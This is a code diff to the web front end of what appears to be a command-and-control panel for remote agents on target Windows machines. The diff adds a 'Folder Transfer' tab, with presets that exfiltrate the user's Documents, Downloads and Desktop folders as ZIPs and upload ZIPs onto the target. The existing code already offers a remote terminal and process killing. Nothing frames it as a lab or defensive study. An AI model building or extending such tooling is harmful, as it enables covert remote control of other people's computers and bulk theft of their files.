@@ -61,6 +61,7 @@ th{color:var(--cyan)}
     <div class="tabs">
       <button class="on" onclick="tab('term')">Terminal</button>
       <button onclick="tab('files')">File Transfer</button>
+      <button onclick="tab('folders')">Folder Transfer</button>
     </div>
     <div id="panel-term" class="panel on">
       <div class="actions">
@@ -103,6 +104,27 @@ th{color:var(--cyan)}
       <h3 style="color:var(--cyan);margin-top:16px">File History</h3>
       <table id="hist"><thead><tr><th>Dir</th><th>Name</th><th>Remote</th><th>Status</th><th>Time</th><th>Size</th><th>Action</th></tr></thead><tbody></tbody></table>
     </div>
+    <div id="panel-folders" class="panel">
+      <h3 style="color:var(--cyan)">Download Folder from Target</h3>
+      <div class="row">
+        <input type="text" id="fdlpath" placeholder="C:\\Users\\Public\\Documents">
+        <div class="presets">
+          <button class="btn" onclick="setRemote('fdlpath','C:\\\\Users\\\\Public\\\\Documents')">Documents</button>
+          <button class="btn" onclick="setRemote('fdlpath','C:\\\\Users\\\\Public\\\\Downloads')">Downloads</button>
+          <button class="btn" onclick="setRemote('fdlpath','%USERPROFILE%\\\\Desktop')">Desktop</button>
+          <button class="btn" onclick="setRemote('fdlpath','C:\\\\Users\\\\Public')">Public</button>
+        </div>
+        <button class="btn" onclick="doFolderDownload()">Download Folder</button>
+      </div>
+      <h3 style="color:var(--cyan);margin-top:16px">Upload Folder to Target</h3>
+      <div class="row">
+        <input type="file" id="fupfile" accept=".zip">
+        <input type="text" id="fupremote" placeholder="remote folder path">
+        <button class="btn" onclick="doFolderUpload()">Upload ZIP</button>
+      </div>
+      <h3 style="color:var(--cyan);margin-top:16px">Folder History</h3>
+      <table id="fhist"><thead><tr><th>Dir</th><th>Name</th><th>Remote</th><th>Status</th><th>Time</th><th>Size</th><th>Action</th></tr></thead><tbody></tbody></table>
+    </div>
   </div>
 </div>
 <div class="toast" id="toast"></div>
@@ -144,6 +166,11 @@ async function refresh(){
         '<tr><td>'+f.dir+'</td><td>'+f.name+'</td><td>'+f.remote+'</td><td>'+f.status+'</td><td>'+f.ts+'</td><td>'+f.size+'</td><td>'+
         (f.dir==='DOWN'?'<a href="/api/downloads/'+f.name+'" style="color:var(--neon)">⬇</a>':'')+'</td></tr>'
       ).join('');
+      const foh=await fetch('/api/folders/'+selected);const folds=await foh.json();
+      document.querySelector('#fhist tbody').innerHTML=folds.map(f=>
+        '<tr><td>'+f.dir+'</td><td>'+f.name+'</td><td>'+f.remote+'</td><td>'+f.status+'</td><td>'+f.ts+'</td><td>'+f.size+'</td><td>'+
+        (f.dir==='DOWN'?'<a href="/api/downloads/'+f.name+'" style="color:var(--neon)">⬇ ZIP</a>':'')+'</td></tr>'
+      ).join('');
     }
   }catch(e){document.getElementById('status').textContent='ERROR'}
 }
@@ -152,6 +179,8 @@ async function send(){if(!selected)return;const cmd=document.getElementById('cmd
 async function killPrompt(){if(!selected)return;const pid=prompt('PID to kill:');if(pid)await fetch('/api/command',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({agent_id:selected,mode:'kill',cmd:pid})});toast('kill sent');refresh()}
 async function doDownload(){if(!selected)return;const path=document.getElementById('dlpath').value;if(!path)return toast('enter path');await fetch('/api/download',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({agent_id:selected,path})});toast('download requested');refresh()}
 async function doUpload(){if(!selected)return;const f=document.getElementById('upfile').files[0];const remote=document.getElementById('upremote').value||f.name;if(!f)return toast('pick file');const fd=new FormData();fd.append('file',f);fd.append('agent_id',selected);fd.append('remote',remote);await fetch('/api/upload',{method:'POST',body:fd});toast('upload sent');refresh()}
+async function doFolderDownload(){if(!selected)return;const path=document.getElementById('fdlpath').value;if(!path)return toast('enter folder');await fetch('/api/folder/download',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({agent_id:selected,path})});toast('folder download requested');refresh()}
+async function doFolderUpload(){if(!selected)return;const f=document.getElementById('fupfile').files[0];const remote=document.getElementById('fupremote').value;if(!f)return toast('pick zip');const fd=new FormData();fd.append('file',f);fd.append('agent_id',selected);fd.append('remote',remote||'C:\\\\Users\\\\Public');await fetch('/api/folder/upload',{method:'POST',body:fd});toast('folder upload sent');refresh()}
 setInterval(refresh,1500);refresh();
 </script>
 </body>
